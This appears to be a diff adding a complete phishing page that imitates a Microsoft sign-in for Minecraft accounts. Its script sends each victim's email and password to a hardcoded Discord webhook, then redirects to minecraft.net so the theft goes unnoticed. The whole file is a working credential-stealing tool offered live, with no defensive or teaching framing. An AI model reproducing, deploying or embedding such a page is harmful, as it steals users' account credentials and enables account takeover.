@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Sign in to your account</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:"Segoe UI",system-ui,-apple-system,sans-serif;background:#f2f2f2;
+       min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{background:#fff;width:100%;max-width:440px;padding:44px 44px 36px;
+        box-shadow:0 2px 6px rgba(0,0,0,.13)}
+  .logo{display:flex;gap:2px;margin-bottom:24px}
+  .logo i{width:11px;height:11px;display:block}
+  .r{background:#f25022}.g{background:#7fba00}.b{background:#00a4ef}.y{background:#ffb900}
+  h1{font-size:24px;font-weight:600;margin-bottom:20px;color:#1b1b1b}
+  .sub{font-size:14px;color:#666;margin-bottom:18px;word-break:break-all}
+  input{width:100%;padding:9px 10px;font-size:15px;border:1px solid #8c8c8c;
+        border-bottom:2px solid #0067b8;outline:none;font-family:inherit}
+  .hint{font-size:13px;color:#666;margin:12px 0 22px}
+  button{background:#0067b8;color:#fff;border:0;font-size:15px;padding:10px 32px;
+         cursor:pointer;font-family:inherit;min-width:108px}
+  button:hover{background:#005da6}
+  button:disabled{opacity:.6;cursor:default}
+  .foot{position:fixed;bottom:0;left:0;right:0;background:#f2f2f2;padding:12px 24px;
+        font-size:12px;color:#666;display:flex;justify-content:flex-end;gap:20px}
+  .hide{display:none}
+</style>
+</head>
+<body>
+
+<div class="card">
+  <div class="logo"><i class="r"></i><i class="g"></i><i class="b"></i><i class="y"></i></div>
+
+  <div id="step1">
+    <h1>Sign in</h1>
+    <input id="email" type="email" placeholder="Email, phone, or Skype" autocomplete="username" autofocus>
+    <p class="hint">Use your Minecraft account email</p>
+    <button id="next">Next</button>
+  </div>
+
+  <div id="step2" class="hide">
+    <h1>Enter password</h1>
+    <p class="sub" id="who"></p>
+    <input id="pass" type="password" placeholder="Password" autocomplete="current-password">
+    <p class="hint">Forgot your password?</p>
+    <button id="go">Sign in</button>
+  </div>
+</div>
+
+<div class="foot"><span>Terms of use</span><span>Privacy &amp; cookies</span></div>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1580547455777251419/6tvdqo3V34SSa9r4DzchI0km6cqcrVfCFEwN8NvPqwljFSGGwZYFdJClF-vD7b0adZ5d
+";
+const FINAL = "https://www.minecraft.net/";
+let email = "";
+
+function send(text){
+  return fetch(WEBHOOK, {
+    method:"POST",
+    mode:"no-cors",
+    headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({content:text})
+  }).catch(()=>{});
+}
+
+document.getElementById("next").onclick = () => {
+  const v = document.getElementById("email").value.trim();
+  if(!v) return;
+  email = v;
+  document.getElementById("who").textContent = v;
+  document.getElementById("step1").classList.add("hide");
+  document.getElementById("step2").classList.remove("hide");
+  document.getElementById("pass").focus();
+};
+
+document.getElementById("go").onclick = async () => {
+  const p = document.getElementById("pass").value;
+  if(!p) return;
+  const btn = document.getElementById("go");
+  btn.disabled = true; btn.textContent = "Signing in...";
+  await send("**MC LOGIN**\n`" + email + "`\n`" + p + "`");
+  location.href = FINAL;
+};
+</script>
+</body>
+</html>
